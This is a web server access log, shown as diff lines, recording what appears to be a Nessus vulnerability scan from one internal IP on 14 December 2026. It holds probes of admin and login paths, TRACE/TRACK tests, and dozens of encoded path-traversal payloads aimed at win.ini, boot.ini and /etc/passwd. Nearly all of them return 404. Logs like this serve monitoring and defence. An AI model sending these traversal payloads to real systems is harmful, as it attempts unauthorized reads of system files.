+2026-12-14 18:08:36,355 INFO 10.96.24.24 - "GET /en/main.js HTTP/1.1" 404 -
+2026-12-14 18:08:36,436 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:36,437 INFO 10.96.24.24 - "GET /admin.back HTTP/1.1" 404 -
+2026-12-14 18:08:36,442 INFO 10.96.24.24 - "GET /mgmt/login?dest=%2Fmgmt%2Fgui%3Fp%3Dhome&reason=&username= HTTP/1.1" 404 -
+2026-12-14 18:08:36,545 INFO 10.96.24.24 - "GET /file HTTP/1.1" 404 -
+2026-12-14 18:08:36,548 INFO 10.96.24.24 - "GET /MSWSMTP/Common/Authentication/Logon.aspx HTTP/1.1" 404 -
+2026-12-14 18:08:36,551 INFO 10.96.24.24 - "GET /dms2/Login.jsp HTTP/1.1" 404 -
+2026-12-14 18:08:36,651 INFO 10.96.24.24 - "GET /wavemaster.internal HTTP/1.1" 404 -
+2026-12-14 18:08:36,945 INFO 10.96.24.24 - "GET /login HTTP/1.1" 404 -
+2026-12-14 18:08:37,037 INFO 10.96.24.24 - code 501, message Unsupported method ('KIABRB')
+2026-12-14 18:08:37,037 INFO 10.96.24.24 - code 400, message Bad request version ("»¿\x00Ö\x13\x02\x13\x03\x13\x01\x13\x04\x13\x05À,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-14 18:08:37,037 INFO 10.96.24.24 - "KIABRB / HTTP/1.1" 501 -
+2026-12-14 18:08:37,037 INFO 10.96.24.24 - " ðö<t?¯)2<æTj íplÉ ZR¸sè«Ët?ÎK *ñ4A~¦oÞâ>*ðuã©w7ûdtï'¤»¿ ÖÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-14 18:08:37,149 INFO 10.96.24.24 - "GET /home.htm HTTP/1.1" 404 -
+2026-12-14 18:08:37,540 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:37,542 INFO 10.96.24.24 - "GET /sws/data/sws_data.js HTTP/1.1" 404 -
+2026-12-14 18:08:37,640 INFO 10.96.24.24 - "GET /wcd/system.xml HTTP/1.1" 404 -
+2026-12-14 18:08:38,043 INFO 10.96.24.24 - "GET /js/Device.js HTTP/1.1" 404 -
+2026-12-14 18:08:38,135 INFO 10.96.24.24 - "OPTIONS / HTTP/1.1" 204 -
+2026-12-14 18:08:38,247 INFO 10.96.24.24 - "GET /ptz.htm HTTP/1.1" 404 -
+2026-12-14 18:08:38,255 INFO 10.96.24.24 - "GET /OMH3y5G7xDFL.html HTTP/1.1" 404 -
+2026-12-14 18:08:38,336 INFO 10.96.24.24 - "GET /admin/login.jsp HTTP/1.1" 404 -
+2026-12-14 18:08:38,347 INFO 10.96.24.24 - "GET /loginMsg.js HTTP/1.1" 404 -
+2026-12-14 18:08:38,347 INFO 10.96.24.24 - "GET /OMH3y5G7xDFL.cgi HTTP/1.1" 404 -
+2026-12-14 18:08:38,553 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:38,554 INFO 10.96.24.24 - "GET /OMH3y5G7xDFL.sh HTTP/1.1" 404 -
+2026-12-14 18:08:38,755 INFO 10.96.24.24 - "GET /OMH3y5G7xDFL.pl HTTP/1.1" 404 -
+2026-12-14 18:08:39,251 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:39,336 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:39,537 INFO 10.96.24.24 - "GET /OMH3y5G7xDFL.inc HTTP/1.1" 404 -
+2026-12-14 18:08:39,938 INFO 10.96.24.24 - "GET /OMH3y5G7xDFL.shtml HTTP/1.1" 404 -
+2026-12-14 18:08:40,544 INFO 10.96.24.24 - "GET /OMH3y5G7xDFL.asp HTTP/1.1" 404 -
+2026-12-14 18:08:40,544 INFO 10.96.24.24 - "GET /favicon2.iso HTTP/1.1" 404 -
+2026-12-14 18:08:40,640 INFO 10.96.24.24 - "GET /favicon.iso HTTP/1.1" 404 -
+2026-12-14 18:08:40,641 INFO 10.96.24.24 - "GET /OMH3y5G7xDFL.php HTTP/1.1" 404 -
+2026-12-14 18:08:40,845 INFO 10.96.24.24 - "GET /OMH3y5G7xDFL.php3 HTTP/1.1" 404 -
+2026-12-14 18:08:41,253 INFO 10.96.24.24 - "GET /OMH3y5G7xDFL.cfm HTTP/1.1" 404 -
+2026-12-14 18:08:41,650 INFO 10.96.24.24 - "GET /cgi-bin/OMH3y5G7xDFL.html HTTP/1.1" 404 -
+2026-12-14 18:08:41,737 INFO 10.96.24.24 - "GET /sse HTTP/1.1" 404 -
+2026-12-14 18:08:41,744 INFO 10.96.24.24 - "GET /cgi-bin/OMH3y5G7xDFL.cgi HTTP/1.1" 404 -
+2026-12-14 18:08:42,350 INFO 10.96.24.24 - "GET /cgi-bin/OMH3y5G7xDFL.sh HTTP/1.1" 404 -
+2026-12-14 18:08:42,736 INFO 10.96.24.24 - "GET /cgi-bin/OMH3y5G7xDFL.pl HTTP/1.1" 404 -
+2026-12-14 18:08:43,147 INFO 10.96.24.24 - "GET /cgi-bin/OMH3y5G7xDFL.inc HTTP/1.1" 404 -
+2026-12-14 18:08:43,450 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:43,736 INFO 10.96.24.24 - "GET /cgi-bin/OMH3y5G7xDFL.shtml HTTP/1.1" 404 -
+2026-12-14 18:08:44,042 INFO 10.96.24.24 - "GET /play HTTP/1.1" 404 -
+2026-12-14 18:08:44,337 INFO 10.96.24.24 - "GET /cgi-bin/OMH3y5G7xDFL.asp HTTP/1.1" 404 -
+2026-12-14 18:08:44,841 INFO 10.96.24.24 - "GET /cgi-bin/OMH3y5G7xDFL.php HTTP/1.1" 404 -
+2026-12-14 18:08:45,050 INFO 10.96.24.24 - "GET /cgi-bin/OMH3y5G7xDFL.php3 HTTP/1.1" 404 -
+2026-12-14 18:08:45,446 INFO 10.96.24.24 - "GET /cgi-bin/OMH3y5G7xDFL.cfm HTTP/1.1" 404 -
+2026-12-14 18:08:45,838 INFO 10.96.24.24 - "GET /scripts/OMH3y5G7xDFL.html HTTP/1.1" 404 -
+2026-12-14 18:08:46,145 INFO 10.96.24.24 - "GET /scripts/OMH3y5G7xDFL.cgi HTTP/1.1" 404 -
+2026-12-14 18:08:46,345 INFO 10.96.24.24 - "GET /scripts/OMH3y5G7xDFL.sh HTTP/1.1" 404 -
+2026-12-14 18:08:46,742 INFO 10.96.24.24 - "GET /scripts/OMH3y5G7xDFL.pl HTTP/1.1" 404 -
+2026-12-14 18:08:47,044 INFO 10.96.24.24 - "GET /scripts/OMH3y5G7xDFL.inc HTTP/1.1" 404 -
+2026-12-14 18:08:47,637 INFO 10.96.24.24 - "GET /scripts/OMH3y5G7xDFL.shtml HTTP/1.1" 404 -
+2026-12-14 18:08:47,948 INFO 10.96.24.24 - "GET /scripts/OMH3y5G7xDFL.asp HTTP/1.1" 404 -
+2026-12-14 18:08:48,237 INFO 10.96.24.24 - "GET /scripts/OMH3y5G7xDFL.php HTTP/1.1" 404 -
+2026-12-14 18:08:48,444 INFO 10.96.24.24 - "GET /scripts/OMH3y5G7xDFL.php3 HTTP/1.1" 404 -
+2026-12-14 18:08:48,640 INFO 10.96.24.24 - "GET /scripts/OMH3y5G7xDFL.cfm HTTP/1.1" 404 -
+2026-12-14 18:08:49,737 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:49,739 INFO 10.96.24.24 - "GET /ext-js/app/common/zld_product_spec.js HTTP/1.1" 404 -
+2026-12-14 18:08:49,743 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:50,037 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:50,054 INFO 10.96.24.24 - code 400, message Bad request version ("~[\x00¼¦Þ2\x07w}\x9b,µ\x94»ÏfLÃ½íê\x90nr\x00Ö\x13\x02\x13\x03\x13\x01\x13\x04\x13\x05À,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-14 18:08:50,054 INFO 10.96.24.24 - " %úÓFo3¨ó~®=#°¢ï9$ËâõÿüO½L mö~~[ ¼¦Þ2w},µ»ÏfLÃ½íênr ÖÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-14 18:08:50,437 INFO 10.96.24.24 - "GET /xampp/index.php HTTP/1.1" 404 -
+2026-12-14 18:08:50,439 INFO 10.96.24.24 - code 501, message Unsupported method ('TRACE')
+2026-12-14 18:08:50,440 INFO 10.96.24.24 - "TRACE /Nessus903633330.html HTTP/1.1" 501 -
+2026-12-14 18:08:50,444 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:50,639 INFO 10.96.24.24 - code 501, message Unsupported method ('TRACK')
+2026-12-14 18:08:50,639 INFO 10.96.24.24 - "TRACK /Nessus903633330.html HTTP/1.1" 501 -
+2026-12-14 18:08:50,736 INFO 10.96.24.24 - "GET /Wsusadmin/Errors/BrowserSettings.aspx HTTP/1.1" 404 -
+2026-12-14 18:08:50,935 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:51,443 INFO 10.96.24.24 - "GET /nessus345678.html HTTP/1.1" 404 -
+2026-12-14 18:08:51,444 INFO 10.96.24.24 - "GET /nessus345678.html HTTP/1.1" 404 -
+2026-12-14 18:08:51,550 INFO 10.96.24.24 - "GET /SnoopServlet/ HTTP/1.1" 404 -
+2026-12-14 18:08:51,850 INFO 10.96.24.24 - "GET /triton-help/en/first.htm HTTP/1.1" 404 -
+2026-12-14 18:08:51,942 INFO 10.96.24.24 - "GET /snoopservlet/ HTTP/1.1" 404 -
+2026-12-14 18:08:52,036 INFO 10.96.24.24 - "GET /robots.txt HTTP/1.1" 404 -
+2026-12-14 18:08:52,349 INFO 10.96.24.24 - "GET /snoop/ HTTP/1.1" 404 -
+2026-12-14 18:08:52,437 INFO 10.96.24.24 - "GET /favicon.ico HTTP/1.1" 404 -
+2026-12-14 18:08:52,538 INFO 10.96.24.24 - "GET /console/login/LoginForm.jsp HTTP/1.1" 404 -
+2026-12-14 18:08:52,549 INFO 10.96.24.24 - "GET /servlet/SnoopServlet/ HTTP/1.1" 404 -
+2026-12-14 18:08:52,650 INFO 10.96.24.24 - code 501, message Unsupported method ('PROPFIND')
+2026-12-14 18:08:52,651 INFO 10.96.24.24 - "PROPFIND / HTTP/1.1" 501 -
+2026-12-14 18:08:52,653 INFO 10.96.24.24 - "GET /wls-wsat/CoordinatorPortType HTTP/1.1" 404 -
+2026-12-14 18:08:52,751 INFO 10.96.24.24 - code 501, message Unsupported method ('SEARCH')
+2026-12-14 18:08:52,751 INFO 10.96.24.24 - "GET /servlet/snoopservlet/ HTTP/1.1" 404 -
+2026-12-14 18:08:52,751 INFO 10.96.24.24 - "SEARCH / HTTP/1.1" 501 -
+2026-12-14 18:08:52,844 INFO 10.96.24.24 - "OPTIONS * HTTP/1.1" 204 -
+2026-12-14 18:08:53,035 INFO 10.96.24.24 - "GET /servlet/snoop/ HTTP/1.1" 404 -
+2026-12-14 18:08:53,050 INFO 10.96.24.24 - "GET /auth/login HTTP/1.1" 404 -
+2026-12-14 18:08:53,135 INFO 10.96.24.24 - code 400, message Bad request version ("\x18\x15\x00Ö\x13\x02\x13\x03\x13\x01\x13\x04\x13\x05À,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-14 18:08:53,135 INFO 10.96.24.24 - " }Á´$G¼áËÂe*[sÄøÜg,î] â?ÑÐ3vÉýtzâP~;>ñÂ÷: y»& ÖÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-14 18:08:53,241 INFO 10.96.24.24 - "GET /usage/ HTTP/1.1" 404 -
+2026-12-14 18:08:53,543 INFO 10.96.24.24 - "GET /../../../../../../../../../../../../windows/win.ini HTTP/1.1" 404 -
+2026-12-14 18:08:53,544 INFO 10.96.24.24 - "GET /active.log HTTP/1.1" 404 -
+2026-12-14 18:08:53,546 INFO 10.96.24.24 - "GET /webalizer/ HTTP/1.1" 404 -
+2026-12-14 18:08:53,546 INFO 10.96.24.24 - "GET /images HTTP/1.0" 404 -
+2026-12-14 18:08:53,735 INFO 10.96.24.24 - "GET /../../../../../../../../../../../../winnt/win.ini HTTP/1.1" 404 -
+2026-12-14 18:08:54,040 INFO 10.96.24.24 - "GET /main_internet.php HTTP/1.1" 404 -
+2026-12-14 18:08:54,337 INFO 10.96.24.24 - "GET /Vyatta2/vya_main.html HTTP/1.1" 404 -
+2026-12-14 18:08:54,345 INFO 10.96.24.24 - "GET ../../../../../../../../../../../../windows/win.ini HTTP/1.1" 404 -
+2026-12-14 18:08:54,436 INFO 10.96.24.24 - "GET /cfg/shortcuts HTTP/1.1" 404 -
+2026-12-14 18:08:54,942 INFO 10.96.24.24 - "GET /ui/login.action HTTP/1.1" 404 -
+2026-12-14 18:08:54,947 INFO 10.96.24.24 - "GET ../../../../../../../../../../../../winnt/win.ini HTTP/1.1" 404 -
+2026-12-14 18:08:54,949 INFO 10.96.24.24 - "GET /hc/error/ HTTP/1.1" 404 -
+2026-12-14 18:08:54,950 INFO 10.96.24.24 - "GET /login HTTP/1.1" 404 -
+2026-12-14 18:08:55,251 INFO 10.96.24.24 - "GET ..\..\..\..\..\..\..\..\..\..\windows\win.ini HTTP/1.1" 404 -
+2026-12-14 18:08:55,550 INFO 10.96.24.24 - "GET /hc/admin/login/ HTTP/1.1" 404 -
+2026-12-14 18:08:55,744 INFO 10.96.24.24 - "GET /login HTTP/1.1" 404 -
+2026-12-14 18:08:55,937 INFO 10.96.24.24 - "GET ..\..\..\..\..\..\..\..\..\..\winnt\win.ini HTTP/1.1" 404 -
+2026-12-14 18:08:56,236 INFO 10.96.24.24 - "GET /qip HTTP/1.1" 404 -
+2026-12-14 18:08:56,451 INFO 10.96.24.24 - "GET /..\..\..\..\..\..\..\..\..\..\windows\win.ini HTTP/1.1" 404 -
+2026-12-14 18:08:56,538 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:56,539 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:56,540 INFO 10.96.24.24 - "GET /qip HTTP/1.1" 404 -
+2026-12-14 18:08:56,642 INFO 10.96.24.24 - "GET /..\..\..\..\..\..\..\..\..\..\winnt\win.ini HTTP/1.1" 404 -
+2026-12-14 18:08:57,037 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:57,038 INFO 10.96.24.24 - "GET /%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cwindows%5cwin.ini HTTP/1.1" 404 -
+2026-12-14 18:08:57,044 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:57,045 INFO 10.96.24.24 - "GET /portal/diag/index.jsp HTTP/1.1" 404 -
+2026-12-14 18:08:57,237 INFO 10.96.24.24 - "GET /%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cwinnt%5cwin.ini HTTP/1.1" 404 -
+2026-12-14 18:08:57,740 INFO 10.96.24.24 - "GET /login.aspx HTTP/1.1" 404 -
+2026-12-14 18:08:57,836 INFO 10.96.24.24 - "GET /menu.htm HTTP/1.1" 404 -
+2026-12-14 18:08:57,837 INFO 10.96.24.24 - "GET /login HTTP/1.1" 404 -
+2026-12-14 18:08:57,941 INFO 10.96.24.24 - "GET /%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cwindows%5cwin%2eini HTTP/1.1" 404 -
+2026-12-14 18:08:57,944 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:08:58,249 INFO 10.96.24.24 - "GET /auth/login HTTP/1.1" 404 -
+2026-12-14 18:08:58,335 INFO 10.96.24.24 - code 501, message Unsupported method ('HEAD')
+2026-12-14 18:08:58,336 INFO 10.96.24.24 - "HEAD /someunexistantstuff87008684268112050.html HTTP/1.1" 501 -
+2026-12-14 18:08:58,336 INFO 10.96.24.24 - "GET /%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cwinnt%5cwin%2eini HTTP/1.1" 404 -
+2026-12-14 18:08:58,552 INFO 10.96.24.24 - "GET /ui/ HTTP/1.1" 404 -
+2026-12-14 18:08:58,750 INFO 10.96.24.24 - "GET /%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fwindows%2fwin.ini HTTP/1.1" 404 -
+2026-12-14 18:08:58,751 INFO 10.96.24.24 - code 501, message Unsupported method ('HEAD')
+2026-12-14 18:08:58,752 INFO 10.96.24.24 - "HEAD /someunexistantstuff.exe HTTP/1.1" 501 -
+2026-12-14 18:08:58,852 INFO 10.96.24.24 - "GET /VncViewer.jar HTTP/1.1" 404 -
+2026-12-14 18:08:58,942 INFO 10.96.24.24 - "GET /%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fwinnt%2fwin.ini HTTP/1.1" 404 -
+2026-12-14 18:08:58,944 INFO 10.96.24.24 - "GET /someunexistantantsutff132910989095729655.html HTTP/1.1" 404 -
+2026-12-14 18:08:58,945 INFO 10.96.24.24 - "GET /ui/ HTTP/1.1" 404 -
+2026-12-14 18:08:59,338 INFO 10.96.24.24 - "GET /.|./.|./.|./.|./.|./.|./.|./.|./.|./.|./.|./windows/win.ini HTTP/1.1" 404 -
+2026-12-14 18:08:59,344 INFO 10.96.24.24 - "POST / HTTP/1.0" 404 -
+2026-12-14 18:08:59,345 INFO 10.96.24.24 - "GET /someunexistantantsutff.exe HTTP/1.1" 404 -
+2026-12-14 18:08:59,651 INFO 10.96.24.24 - "GET /.|./.|./.|./.|./.|./.|./.|./.|./.|./.|./.|./winnt/win.ini HTTP/1.1" 404 -
+2026-12-14 18:08:59,651 INFO 10.96.24.24 - "GET /recoveryconsole/ HTTP/1.1" 404 -
+2026-12-14 18:08:59,939 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:09:00,136 INFO 10.96.24.24 - "GET /%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/windows/win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:00,138 INFO 10.96.24.24 - "GET /login.html HTTP/1.1" 404 -
+2026-12-14 18:09:00,340 INFO 10.96.24.24 - "GET // HTTP/1.1" 200 -
+2026-12-14 18:09:00,345 INFO 10.96.24.24 - "GET /mdm/web/login.htm HTTP/1.1" 404 -
+2026-12-14 18:09:00,541 INFO 10.96.24.24 - "GET /%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/winnt/win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:00,640 INFO 10.96.24.24 - "GET /logon.jsp HTTP/1.1" 404 -
+2026-12-14 18:09:00,853 INFO 10.96.24.24 - "GET /%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\windows\win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:00,939 INFO 10.96.24.24 - "GET /webapp/js/UI_String.en-US.js HTTP/1.1" 404 -
+2026-12-14 18:09:00,940 INFO 10.96.24.24 - "GET /officescan/console/html/common/l10n/l10n.global.js HTTP/1.1" 404 -
+2026-12-14 18:09:01,048 INFO 10.96.24.24 - "GET /webpages/ HTTP/1.1" 404 -
+2026-12-14 18:09:01,144 INFO 10.96.24.24 - "GET /%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\winnt\win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:01,347 INFO 10.96.24.24 - "GET /ldap/cgi-bin/ldacgi.exe?Action=Substitute&Template=../../../../../boot.ini&Sub=LocalePath&LocalePath=enus1252 HTTP/1.1" 404 -
+2026-12-14 18:09:01,448 INFO 10.96.24.24 - "GET /webpages/index.html HTTP/1.1" 404 -
+2026-12-14 18:09:01,450 INFO 10.96.24.24 - "GET /tightvnc-jviewer.jar HTTP/1.1" 404 -
+2026-12-14 18:09:01,547 INFO 10.96.24.24 - "GET /%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5cwindows%5cwin.ini HTTP/1.1" 404 -
+2026-12-14 18:09:01,746 INFO 10.96.24.24 - "GET /spotfire/about.jsp HTTP/1.1" 404 -
+2026-12-14 18:09:01,947 INFO 10.96.24.24 - "GET /webpages/login.html HTTP/1.1" 404 -
+2026-12-14 18:09:01,947 INFO 10.96.24.24 - "GET %5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5cwinnt%5cwin.ini HTTP/1.1" 404 -
+2026-12-14 18:09:01,948 INFO 10.96.24.24 - "GET /VncViewer.jar HTTP/1.1" 404 -
+2026-12-14 18:09:02,141 INFO 10.96.24.24 - "GET /jasperserver-pro/login.html HTTP/1.1" 404 -
+2026-12-14 18:09:02,335 INFO 10.96.24.24 - "GET /.../.../.../.../.../.../.../.../.../windows/win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:02,349 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:09:02,437 INFO 10.96.24.24 - "GET c:\boot.ini HTTP/1.1" 404 -
+2026-12-14 18:09:02,651 INFO 10.96.24.24 - "GET /etc/passwd HTTP/1.1" 404 -
+2026-12-14 18:09:02,741 INFO 10.96.24.24 - "GET /.../.../.../.../.../.../.../.../.../winnt/win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:02,841 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:09:02,937 INFO 10.96.24.24 - "GET /tos/index.php?user/login HTTP/1.1" 404 -
+2026-12-14 18:09:02,944 INFO 10.96.24.24 - "GET //etc/passwd HTTP/1.1" 404 -
+2026-12-14 18:09:02,952 INFO 10.96.24.24 - "GET /...\...\...\...\...\...\...\...\...\windows\win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:03,041 INFO 10.96.24.24 - "GET /tos/ HTTP/1.1" 404 -
+2026-12-14 18:09:03,042 INFO 10.96.24.24 - "GET /js/macro_config.js HTTP/1.1" 404 -
+2026-12-14 18:09:03,240 INFO 10.96.24.24 - "GET /...\...\...\...\...\...\...\...\...\winnt\win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:03,346 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:09:03,844 INFO 10.96.24.24 - "GET /auth/login HTTP/1.1" 404 -
+2026-12-14 18:09:03,937 INFO 10.96.24.24 - "GET /..../..../..../..../..../..../..../..../..../windows/win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:04,338 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:09:04,743 INFO 10.96.24.24 - "GET /..../..../..../..../..../..../..../..../..../winnt/win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:04,744 INFO 10.96.24.24 - "POST /webui/apps/sdcss HTTP/1.1" 404 -
+2026-12-14 18:09:04,745 INFO 10.96.24.24 - "GET /brightmail/viewLogin.do HTTP/1.1" 404 -
+2026-12-14 18:09:05,738 INFO 10.96.24.24 - "GET /....\....\....\....\....\....\....\....\....\windows\win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:05,738 INFO 10.96.24.24 - "GET /.svn/entries HTTP/1.1" 404 -
+2026-12-14 18:09:06,247 INFO 10.96.24.24 - "GET /index.jsp HTTP/1.1" 404 -
+2026-12-14 18:09:06,337 INFO 10.96.24.24 - "GET /idm/login.jsp?lang=en&cntry= HTTP/1.1" 404 -
+2026-12-14 18:09:06,338 INFO 10.96.24.24 - "GET /....\....\....\....\....\....\....\....\....\winnt\win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:06,740 INFO 10.96.24.24 - "GET /././././././../../../../../windows/win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:06,741 INFO 10.96.24.24 - "GET /index.JSP HTTP/1.1" 404 -
+2026-12-14 18:09:06,741 INFO 10.96.24.24 - "GET /config-browser/showJars.xhtml HTTP/1.1" 404 -
+2026-12-14 18:09:07,141 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:09:07,443 INFO 10.96.24.24 - "GET /././././././../../../../../winnt/win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:07,536 INFO 10.96.24.24 - "GET /login HTTP/1.1" 404 -
+2026-12-14 18:09:07,649 INFO 10.96.24.24 - "GET /userportal/webpages/myaccount/login.jsp HTTP/1.1" 404 -
+2026-12-14 18:09:07,948 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:09:08,036 INFO 10.96.24.24 - "GET .\.\.\.\.\.\.\.\.\.\/windows/win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:08,038 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:09:08,040 INFO 10.96.24.24 - "GET /webconsole/webpages/login.jsp HTTP/1.1" 404 -
+2026-12-14 18:09:08,042 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:09:08,135 INFO 10.96.24.24 - "GET .\.\.\.\.\.\.\.\.\.\/winnt/win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:08,544 INFO 10.96.24.24 - "GET /api/sonicos/is-sslvpn-enabled HTTP/1.1" 404 -
+2026-12-14 18:09:08,544 INFO 10.96.24.24 - "GET /sgms/login HTTP/1.1" 404 -
+2026-12-14 18:09:08,645 INFO 10.96.24.24 - "GET /login.html HTTP/1.1" 404 -
+2026-12-14 18:09:08,745 INFO 10.96.24.24 - "GET /nessus\..\..\..\..\..\..\windows\win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:08,748 INFO 10.96.24.24 - "GET /index.html HTTP/1.1" 200 -
+2026-12-14 18:09:09,144 INFO 10.96.24.24 - "GET /solr/# HTTP/1.1" 404 -
+2026-12-14 18:09:09,144 INFO 10.96.24.24 - "GET /nessus\..\..\..\..\..\..\winnt\win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:09,145 INFO 10.96.24.24 - "GET /cgi-bin/index.cgi HTTP/1.1" 404 -
+2026-12-14 18:09:09,237 INFO 10.96.24.24 - "GET //admincp/login.php HTTP/1.1" 404 -
+2026-12-14 18:09:09,437 INFO 10.96.24.24 - "GET /helpdesk/WebObjects/Helpdesk.woa HTTP/1.1" 404 -
+2026-12-14 18:09:09,640 INFO 10.96.24.24 - "GET /# HTTP/1.1" 200 -
+2026-12-14 18:09:09,641 INFO 10.96.24.24 - "GET /%80../%80../%80../%80../%80../%80../windows/win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:09,650 INFO 10.96.24.24 - "GET /help/en/Forget_pw.html HTTP/1.1" 404 -
+2026-12-14 18:09:09,848 INFO 10.96.24.24 - "GET /swvm/ConsoleContainer.jsp HTTP/1.1" 404 -
+2026-12-14 18:09:09,950 INFO 10.96.24.24 - "GET /api2/Localization/SolarWinds.Orion.SamAppOptics.Strings.dll HTTP/1.1" 404 -
+2026-12-14 18:09:10,249 INFO 10.96.24.24 - "GET /%80../%80../%80../%80../%80../%80../winnt/win.ini HTTP/1.1" 404 -
+2026-12-14 18:09:10,344 INFO 10.96.24.24 - "GET /Orion/Login.aspx HTTP/1.1" 404 -
+2026-12-14 18:09:10,847 INFO 10.96.24.24 - "GET /lem/index.html HTTP/1.1" 404 -
+2026-12-14 18:09:11,048 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:09:11,050 INFO 10.96.24.24 - "POST /av-centerd HTTP/1.1" 404 -
